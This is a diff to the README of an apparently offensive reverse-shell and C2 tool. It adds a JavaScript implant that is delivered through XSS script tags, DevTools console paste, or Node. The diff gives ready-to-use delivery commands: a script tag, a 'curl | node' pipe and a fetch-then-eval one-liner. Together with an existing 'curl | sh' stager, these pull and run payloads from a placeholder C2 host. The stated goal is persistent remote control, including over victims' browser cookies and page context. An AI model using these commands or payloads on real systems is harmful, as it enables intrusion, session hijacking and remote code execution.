@@ -17,6 +17,7 @@ A single-host, multi-transport reverse-shell catcher with a browser dashboard.
 |---|---|
 | 🌐 **Transports** | Raw TCP · TLS · HTTP webshell |
 | 🔗 **Mux client** | Persistent WebSocket/protobuf implant: real PTY, file manager, proxy, auto-reconnect |
+| 🟨 **JS shell** | Zero-dependency JS payload for browsers (DevTools/XSS) and Node 22+ (`/dl/jsh`): persistent JS REPL + Node OS shells over `/mux` |
 | 🖥️ **Dashboard** | Live sessions, full PTY terminal with resize + mouse support |
 | 📁 **File tools** | Per-host file transfer, native file-system browser, streaming upload/download |
 | 🌐 **HTTP CONNECT proxy** | Per-mux-host proxy with Basic auth (great for pivoting) |
@@ -153,6 +154,37 @@ runs the binary, useful when the target can type only a short command:
 # Linux/macOS target
 curl -sL 'https://rsl.example.com/dl/s?token=YOUR_BUILD_TOKEN&os=linux' | sh
 ```
+
+### JavaScript shell (browser & Node)
+
+`GET /dl/jsh?token=YOUR_BUILD_TOKEN` serves a single-file, dependency-free
+JavaScript payload that connects back to `/mux` and advertises
+`FEATURE_JS_SHELL`. No native binary or `npm install` is needed on the target:
+
+- **Browser / DevTools / XSS:** load it with a script tag or paste it into the
+  console. It auto-opens a persistent JavaScript REPL in that tab's global
+  context (`document`, `window`, `fetch`, cookies, etc.).
+  ```html
+  <script src="https://rsl.example.com/dl/jsh?token=YOUR_BUILD_TOKEN"></script>
+  ```
+- **Node 22+ (Linux, macOS, Windows):** pipe it straight into Node. You get
+  both a persistent VM-backed JavaScript REPL (`+ js`) and regular OS shell
+  channels (`bash`, `cmd`, `powershell`, `sh -c ...`).
+  ```bash
+  curl -sL 'https://rsl.example.com/dl/jsh?token=YOUR_BUILD_TOKEN' | node
+  ```
+  ```powershell
+  node -e "fetch('https://rsl.example.com/dl/jsh?token=YOUR_BUILD_TOKEN').then(r=>r.text()).then(eval)"
+  ```
+
+Add `&raw=1` to `/dl/jsh` to download the bare library without the injected
+`globalThis.__RSL_CONFIG__` auto-connect block, then call
+`rslShell({ server: 'wss://rsl.example.com/mux', token: '...' })` yourself.
+In the dashboard, JS sessions have a `js` badge: type expressions at the
+`js>` prompt (multi-line input and top-level `await` are supported), use
+`/reset` to clear a pending multi-line buffer / Node VM context, and `Ctrl+D`
+on an empty line to close the channel. All snippets are also in the
+dashboard's **Payloads** modal.
 
 ### Build from the dashboard
 
@@ -317,8 +349,9 @@ or `X-API-Token: <token>` so programmatic clients such as the remote CLI can
 connect without a session cookie.
 
 Mux hosts advertise a feature bitmap in their `Hello` message. The dashboard
-uses it to hide controls (file transfer, file manager, proxy) that older
-clients do not support.
+uses it to hide controls (file transfer, file manager, proxy, JS shell) that
+older clients do not support. Hosts with `Hello.runtime = "browser"` only
+support `js` channels.
 
 ## 🔒 Security
 
